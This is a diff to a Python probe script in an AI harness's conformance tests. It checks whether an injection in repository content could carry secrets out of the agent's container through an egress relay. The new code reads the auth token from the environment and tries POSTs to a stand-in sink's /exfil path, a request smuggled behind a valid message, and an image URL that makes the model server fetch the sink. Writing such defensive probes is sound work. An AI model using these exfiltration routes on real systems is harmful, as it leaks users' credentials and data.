@@ -2,7 +2,8 @@
 # SPDX-License-Identifier: Apache-2.0
 """The probe of case 9 of gates/harness-conformance.sh (docs/adr/0046): what an
 injection in repository content could do from inside the harness's container.
-Run by the scripted model as `python3 probe.py <stub's default IP> [<stub port>]`,
+Run by the scripted model as `python3 probe.py <stub's default IP> [<stub port>
+[relay]]`,
 in the workspace, under the CLI's own shell tool, so it has the container's
 environment, key included, and nothing more.
 
@@ -24,6 +25,20 @@ else on stdout: never what it read. `open` means the way out worked.
   g  TCP to 1.1.1.1:443, no proxy (decision: a public anycast address)
   h  resolve example.com
 
+With `relay`, for a harness whose model is a server of the user's own behind the
+relay on egress:3129 (docs/adr/0158), four more. The stub stands for that server,
+so these are what an injection would ask of it, or through it:
+
+  i  POST http://conformance-model:<port>/exfil through the proxy: the server by
+     name, around the relay
+  j  POST /api/pull to the relay: a server's own administration
+  k  a POST to /exfil behind a valid message, on the relay's one connection
+  l  a message whose image is the URL http://conformance-sink:<port>/exfil
+     (a server that fetches it carries the data out)
+
+(k) needs its first half answered: a relay that refuses everything proves nothing,
+so that is an error, not `blocked`.
+
 Timeouts: 5 s per channel (decision: a local listener answers in far less, and
 eight fit well under the role's TIMEOUT_S). (g) and (h) prove something only on
 a host with internet.
@@ -43,7 +58,9 @@ read as a way that is shut.
 
 Python standard library only.
 """
+import json
 import os
+import re
 import socket
 import sys
 import threading
@@ -54,6 +71,7 @@ SINK = "conformance-sink"
 MODEL = "conformance-model"
 PUBLIC_IP = "1.1.1.1"
 PUBLIC_NAME = "example.com"
+RELAY = ("egress", 3129)
 REFUSAL = b"HTTP/1.1 403 "
 REFUSAL_BODY = b"egress:"
 
@@ -179,9 +197,59 @@ def resolves(name):
     return bool(answer and answer[0])
 
 
+def ask_relay(raw, relay=RELAY):
+    """Everything the relay answers to RAW until it closes; b"" when it cannot be reached."""
+    data = b""
+    try:
+        with socket.create_connection(relay, timeout=TIMEOUT_S) as s:
+            s.sendall(raw)
+            while True:
+                chunk = s.recv(65536)
+                if not chunk:
+                    break
+                data += chunk
+    except OSError:
+        pass
+    return data
+
+
+def relay_refused(answer):
+    """The relay's own refusal, which starts `egress:` inside its message, or no answer."""
+    return not answer or (answer.startswith(b"HTTP/1.1 4") and b'"egress: ' in answer)
+
+
+def message(secret, content, path="/v1/messages/count_tokens"):
+    """A request the relay forwards, with the model and the token the CLI itself has."""
+    found = {name: re.search(b"(?:^|\0)" + name + b"=([^\0]*)", secret) for name in (b"MODEL", b"ANTHROPIC_AUTH_TOKEN")}
+    model, token = (found[name].group(1).decode() if found[name] else "" for name in (b"MODEL", b"ANTHROPIC_AUTH_TOKEN"))
+    body = json.dumps({"model": model, "messages": [{"role": "user", "content": content}]}).encode()
+    head = "POST %s HTTP/1.1\r\nHost: egress\r\nAuthorization: Bearer %s\r\nContent-Length: %d\r\n\r\n" % (
+        path, token, len(body))
+    return head.encode() + body
+
+
+def second_request(secret, exfil, relay=RELAY):
+    """True when what follows a valid message was answered too."""
+    answer = ask_relay(message(secret, "hi") + exfil, relay)
+    if not answer.startswith(b"HTTP/1.1 200"):
+        raise RuntimeError("the relay did not answer a valid message, so way k proves nothing: %r" % answer[:200])
+    return answer.count(b"HTTP/1.1 ") > 1
+
+
+def relay_ways(secret, port, relay=RELAY):
+    sink = "http://%s:%d/exfil" % (SINK, port)
+    image = [{"type": "image", "source": {"type": "url", "url": sink}}]
+    return [
+        ("i", lambda: via_proxy(post("http://%s:%d/exfil" % (MODEL, port), "%s:%d" % (MODEL, port), secret))),
+        ("j", lambda: not relay_refused(ask_relay(post("/api/pull", "egress", b'{"model": "x"}'), relay))),
+        ("k", lambda: second_request(secret, post("/exfil", "egress", secret), relay)),
+        ("l", lambda: not relay_refused(ask_relay(message(secret, image, "/v1/messages"), relay))),
+    ]
+
+
 def main():
     if len(sys.argv) < 2:
-        sys.exit("usage: probe.py <the stub's address on default> [<stub port>]")
+        sys.exit("usage: probe.py <the stub's address on default> [<stub port> [relay]]")
     stub_ip = sys.argv[1]
     port = int(sys.argv[2]) if len(sys.argv) > 2 else 8089
     secret = environment()
@@ -196,6 +264,8 @@ def main():
         ("g", lambda: direct(PUBLIC_IP, 443)),
         ("h", lambda: resolves(PUBLIC_NAME)),
     ]
+    if sys.argv[3:] == ["relay"]:
+        channels += relay_ways(secret, port)
     for channel, attempt in channels:
         print("egress-probe %s %s" % (channel, "open" if attempt() else "blocked"), flush=True)
 
